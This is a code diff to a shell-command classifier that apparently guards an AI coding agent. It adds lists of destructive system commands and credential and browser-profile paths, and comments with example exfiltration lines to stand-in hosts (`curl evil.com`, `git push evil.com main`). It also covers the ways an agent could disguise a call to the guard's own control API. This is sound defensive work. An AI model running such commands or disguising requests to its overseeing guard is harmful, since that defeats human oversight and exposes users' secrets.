@@ -163,6 +163,8 @@ const TOOLCHAIN = new Set([
 const GIT_READ = new Set(['status', 'log', 'diff', 'show', 'blame', 'ls-files', 'remote'])
 /** Git subcommands that destroy local state. */
 const PRIVILEGE = new Set(['sudo', 'su', 'doas', 'pkexec'])
+/** Destructive commands whose operands are words or devices, never "a file inside the workspace". */
+const SYSTEM_WIDE = new Set(['shutdown', 'reboot', 'halt', 'poweroff', 'mkfs', 'fdisk', 'parted', 'wipefs', 'mkswap', 'mount', 'umount', 'crontab', 'at'])
 /** Commands that act on processes/services, not on paths: their arguments are names, so "inside the workspace" is meaningless. */
 const SERVICE = new Set(['kill', 'pkill', 'killall', 'systemctl', 'service', 'launchctl', 'docker', 'podman'])
 const SERVICE_READ_SUB = new Set(['status', 'ps', 'images', 'logs', 'list-units', 'list-unit-files', 'show', 'is-active', 'is-enabled', 'inspect', 'version', 'info'])
@@ -224,8 +226,11 @@ function skipArithmetic(command: string, i: number): number {
  * (bash expands `$VAR`/`$(...)` inside the body, so it can run code) and a
  * heredoc feeding an interpreter (`bash << 'EOF'` — the body IS the program).
  */
-export function splitCommand(command: string): { parts: string[]; opaque: boolean } {
+export function splitCommand(command: string): { parts: string[]; opaque: boolean; ops: string[] } {
   const parts: string[] = []
+  // R18: ops[i] is the operator that follows parts[i] (`;` `|` `||` `&&` `&`, newline = `;`).
+  const ops: string[] = []
+  let openOp = false
   let current = ''
   let quote: string | null = null
   let opaque = false
@@ -305,7 +310,8 @@ export function splitCommand(command: string): { parts: string[]; opaque: boolea
       // sits between `>` and a number, so splitting here would turn a redirect into a
       // second "subcommand" whose first word is `>1` — an unknown binary → ask.
       if (ch === '&' && (prev === '>' || next === '>')) { current += ch; continue }
-      if (current.trim() !== '') parts.push(current.trim())
+      if (current.trim() !== '') { parts.push(current.trim()); ops.push(ch === '\n' ? ';' : ch); openOp = true }
+      else if (openOp && ch !== '\n') ops[ops.length - 1] += ch // `&&`, `||`
       current = ''
       continue
     }
@@ -314,13 +320,13 @@ export function splitCommand(command: string): { parts: string[]; opaque: boolea
   if (current.trim() !== '') parts.push(current.trim())
   if (quote !== null) opaque = true // an unterminated quote: the parser cannot read the rest
   if (parts.length === 0) {
-    if (command.trim() === '') return { parts: [command], opaque: true }
+    if (command.trim() === '') return { parts: [command], opaque: true, ops }
     // A command that is only comments and whitespace does nothing, and that is
     // provable — not an unparseable unit (BUG-68).
-    if (/^\s*(?:#[^\n]*\n?)+\s*$/.test(command)) return { parts: [], opaque: false }
-    return { parts: [command.trim()], opaque: true }
+    if (/^\s*(?:#[^\n]*\n?)+\s*$/.test(command)) return { parts: [], opaque: false, ops }
+    return { parts: [command.trim()], opaque: true, ops }
   }
-  return { parts, opaque }
+  return { parts, opaque, ops }
 }
 
 /** Resolve a relative argument against the workspace root, normalizing `..` segments. */
@@ -460,7 +466,38 @@ function hostsIn(part: string): string[] {
       }
     }
   }
+  // R1: URL-ish operands WITHOUT a scheme (`curl evil.com`, `curl -d @f 1.2.3.4:80/x`, `git push evil.com main`).
+  if (['curl', 'wget', 'http', 'https', 'httpie', 'curlie'].includes(cmd)) {
+    const valueFlags = cmd === 'wget' ? WGET_VALUE_FLAGS : CURL_VALUE_FLAGS
+    const args = argv.slice(1)
+    for (let i = 0; i < args.length; i++) {
+      const a = args[i]
+      if (a.startsWith('--')) { const eq = a.indexOf('='); if (eq !== -1 && /^--(url|proxy|connect-to|resolve)$/.test(a.slice(0, eq))) pushBare(a.slice(eq + 1), out); continue }
+      if (a.startsWith('-') && a.length > 1) { if (a.length === 2 && valueFlags.includes(a[1])) i++; continue }
+      pushBare(a, out)
+    }
+    // A fetch tool whose target could not be read as a host (`curl intranet`) is still a network call to an unknown host: never "no host, so nothing to check".
+    if (out.length === 0 && !/(localhost|127\.0\.0\.1|\[::1\]|0\.0\.0\.0)/.test(part) && !args.every((a) => a.startsWith('-'))) out.push(UNRESOLVED_HOST)
+  }
+  if (cmd === 'git') {
+    const sub = argv[1] ?? ''
+    const pos = argv.slice(2).filter((a) => !a.startsWith('-'))
+    const remote = sub === 'remote' ? (pos[0] === 'add' || pos[0] === 'set-url' ? pos[2] : undefined) : ['push', 'pull', 'fetch', 'clone', 'ls-remote'].includes(sub) ? pos[0] : undefined
+    if (remote !== undefined) pushBare(remote, out)
+  }
   return [...new Set(out)].filter((h) => !/^(localhost|127\.0\.0\.1|\[?::1\]?)$/.test(h)) // loopback is a local service, not the network
+}
+
+/** Placeholder host for a fetch whose target is not a readable host: unlisted by construction, so it never rides an allowlist. */
+export const UNRESOLVED_HOST = '(unresolved-host)'
+const CURL_VALUE_FLAGS = 'AbcdeFHKmoTuwxXyYzECrPUQ'
+const WGET_VALUE_FLAGS = 'OPiebUTtwlQoaDIAXBgnCkNQ'
+// `[user[:pw]@]host[:port][/path]` where host is dotted letters/digits or an IPv4 address.
+const BARE_HOST = /^(?:[^@/\s]+@)?((?:[a-z0-9-]+\.)+[a-z]{2,}|\d{1,3}(?:\.\d{1,3}){3}|\[[0-9a-f:]+\])(?::\d+)?(?:[/?#].*)?$/i
+function pushBare(arg: string, out: string[]): void {
+  if (/^[a-z][a-z0-9+.-]*:\/\//i.test(arg)) return // a scheme URL: already taken by the URL scan
+  const h = BARE_HOST.exec(arg)?.[1]
+  if (h !== undefined) out.push(normalizeHost(h))
 }
 
 /** Normalize a host to the grant key: lowercase, no port, no path, no trailing dot. */
@@ -508,7 +545,7 @@ export function classify(
     }
   }
 
-  const { parts, opaque: unparseable } = splitCommand(command)
+  const { parts, opaque: unparseable, ops } = splitCommand(command)
   let opaque = unparseable
   let cls: EffectClass = 'read-only'
   let insideWorkspace = true
@@ -566,7 +603,7 @@ export function classify(
       }
     } else if (DESTRUCTIVE.has(cmd)) {
       cls = stricter(cls, 'destructive')
-      if (PRIVILEGE.has(cmd)) insideWorkspace = false // sudo/su act on the system, not on a path
+      if (PRIVILEGE.has(cmd) || SYSTEM_WIDE.has(cmd)) insideWorkspace = false // sudo/su/shutdown act on the system, not on a path (R10: `shutdown now` has a junk operand)
       if (SERVICE.has(cmd) && !(argv.length > 1 && SERVICE_READ_SUB.has(argv.find((a, i) => i > 0 && !a.startsWith('-')) ?? ''))) insideWorkspace = false
     } else if (INTERPRETERS.has(cmd)) {
       // A `-c` / `-e` payload is code this parser cannot see into. The command name is
@@ -647,7 +684,7 @@ export function classify(
   // The guard's own control API (tier, rulesheet, revoke). The host authenticates /api
   // requests, but the agent must never be one `curl` away from them either: a command
   // that names the API is a rule-write, which is never auto-allowed or reviewable.
-  if (GUARD_API.test(command)) { cls = 'rule-write'; insideWorkspace = false }
+  if (namesGuardApi(command)) { cls = 'rule-write'; insideWorkspace = false }
 
   // Unreadable code (heredocs, `-c`, substitutions) is judged by what its text says it does, not blocked for being unreadable.
   if (opaque && cls !== 'secrets' && DANGER_TEXT.test(command)) { cls = stricter(cls, 'destructive'); insideWorkspace = false }
@@ -659,7 +696,7 @@ export function classify(
   const commandPart = opaque ? command.trim() : parts.map((p) => words(p).join(' ')).sort().join(' ; ')
   const fingerprint = opaque
     ? `${tool}:opaque:${command.trim()}`
-    : `${tool}:${commandPart}` +
+    : `${tool}:${parts.map((p, i) => words(p).join(' ') + (i < ops.length ? ` ${ops[i]} ` : '')).join('').trim()}` +
       (paths.length > 0 ? ` @ ${[...new Set(paths)].sort().join(', ')}` : '') +
       (hosts.length > 0 ? ` -> ${[...new Set(hosts)].sort().join(', ')}` : '')
 
@@ -667,7 +704,40 @@ export function classify(
 }
 
 /** The plugin's own HTTP routes. */
-const GUARD_API = /\/api\/dsh-vibe-guard\b/i
+const GUARD_API_SEGMENT = 'dsh-vibe-guard'
+
+/**
+ * R2: does the command name the guard's control API? A text regex is not an authority
+ * boundary, so the command is first normalised the way a shell/URL parser would see it:
+ * quotes and backslashes dropped, %xx decoded, `.`/`..`/empty segments collapsed, then each
+ * `/api/<segment>` is tested as a literal, a glob (`*` `?` `[..]`) or a brace list.
+ */
+export function namesGuardApi(command: string): boolean {
+  let t = command
+  for (let i = 0; i < 3; i++) { try { const d = decodeURIComponent(t); if (d === t) break; t = d } catch { t = t.replace(/%([0-9a-f]{2})/gi, (_, h) => String.fromCharCode(parseInt(h, 16))); break } }
+  t = t.replace(/["'`\\]/g, '').replace(/\/(?:\.?\/)+/g, '/')
+  // `x/../api` → drop the segment before each `..`
+  for (let prev = ''; prev !== t;) { prev = t; t = t.replace(/\/[^/\s]+\/\.\.(?=\/|$|\s)/g, '') }
+  for (const m of t.matchAll(/\/api\/([^/\s#]*)/gi)) { // `?` stays: it is a glob char as often as a query separator
+    for (const alt of braceAlternatives(m[1].toLowerCase())) {
+      if (alt.split('?')[0].startsWith(GUARD_API_SEGMENT)) return true
+      if (/[*?[]/.test(alt) && globMatches(alt, GUARD_API_SEGMENT)) return true
+    }
+  }
+  return false
+}
+
+/** `a-{b,c}-d` → `a-b-d`, `a-c-d`, plus the braces-stripped form (`{b}` is just `b`). One level is enough here. */
+function braceAlternatives(seg: string): string[] {
+  const m = /^(.*?)\{([^{}]*)\}(.*)$/.exec(seg)
+  if (m === null) return [seg]
+  return m[2].split(',').flatMap((x) => braceAlternatives(m[1] + x + m[3]))
+}
+
+function globMatches(glob: string, text: string): boolean {
+  const re = glob.replace(/[.+^$(){}|\\]/g, '\\$&').replace(/\*/g, '.*').replace(/\?/g, '.')
+  try { return new RegExp(`^${re}`, 'i').test(text) } catch { return true } // an unreadable glob is treated as a hit
+}
 
 /**
  * `env`, `printenv`, a bare `set` / `export -p` / `declare -p`, and `history` print
@@ -731,7 +801,8 @@ function stricter(a: EffectClass, b: EffectClass): EffectClass {
 export const SECRET_PREFIXES = [
   '/.ssh', '/.gnupg', '/.aws', '/.config/gh', '/.config/gcloud',
   '/.docker/config.json', '/.npmrc', '/.netrc', '/.git-credentials',
-  '/.dsh/secrets',
+  // R10: all of ~/.dsh is the harness's own state (provider auth, profiles, the rulesheet, rules, tier, telemetry).
+  '/.dsh',
   '/Library/Application Support/Google/Chrome',
   '/AppData/Local/Google/Chrome',
   '/.config/google-chrome', '/.mozilla', '/.config/browser',
